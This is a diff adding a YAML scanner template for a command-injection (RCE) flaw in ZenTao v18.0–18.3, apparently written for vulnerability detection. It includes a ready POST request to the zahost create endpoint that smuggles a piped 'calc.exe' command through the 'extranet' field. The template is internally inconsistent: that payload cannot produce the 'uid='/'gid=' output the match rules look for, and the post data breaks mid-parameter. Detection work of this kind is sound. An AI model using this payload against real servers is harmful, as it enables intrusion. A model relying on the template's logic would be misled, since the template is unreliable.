@@ -1,0 +1,77 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0351
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: /zentaopms/www/index.php?m=zahost&f=create
+    Headers: |-
+      Content-Type: application/x-www-form-urlencoded; charset=UTF-8
+      Cookie: zentaosid=fwaf16g51w678678qw686;
+    PostData: |-
+      vsoft=kvm&hostType=physical&name=penson&extranet=xxx.xxx.xxx.xxx%7Ccalc.exe&cpuCores=
+      2&memory=16&diskSize=16&desc=&uid=640be59da4851&type=z
+    AdditionalParams: ""
+    Remark: 探测请求（已归一化：去掉硬编码主机与浏览器噪声头）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=
+      gid=
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: CWE-78
+CvssScore: "9.8"
+Fingerprint: ""
+Lang:
+  - php
+Tags:
+  - rce
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 禅道 v18.0-v18.3 存在后台命令执行漏洞
+    Description: |-
+      禅道后台存在 RCE 漏洞，存在于 V18.0-18.3 之间，经过复现分析，发现漏洞来源于新增加的一个功能模块。
+      响应体出现 `id` 命令输出（uid=/gid=）——命令执行结果回显，是硬证据。
+      回显特征较短，若页面本身含相同字样可能误报（请人工复核命中证据）；无回显的目标应改用反连（oob）类模版。
+      扫描时发送上述探测请求，当响应中出现所述特征时即判定存在该漏洞；未出现则视为不存在或已修复。
+    Solution: 禁止把用户输入拼接进命令执行函数（`system/exec/ProcessBuilder`）；使用参数数组形式调用、对输入做白名单校验；Web 进程降权运行。
+    AffectedProducts: 指纹：app="易软天创-禅道系统"
+  en:
+    Name: ZenTao v18.0-v18.3 Backend Command Execution
+    Description: |-
+      An RCE vulnerability exists in the ZenTao backend, affecting V18.0-18.3; reproduction and analysis found that the vulnerability originates from a newly added feature module.
+      The response body contains `id` command output (uid=/gid=) — command execution result echo, which is hard evidence.
+      The echo signature is short and may cause false positives if the page itself contains the same text (please manually review the matched evidence); targets without echo should use callback (OOB) templates instead.
+    Solution: Do not concatenate user input into command execution functions (`system/exec/ProcessBuilder`); invoke with argument arrays and validate input against a whitelist; run the web process with reduced privileges.
+    AffectedProducts: 'Fingerprint: app="易软天创-禅道系统"'
+PocType: yaml
+AddTime: 2026-09-20T00:00:00+08:00
+References: https://github.com/dontian122/POC
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
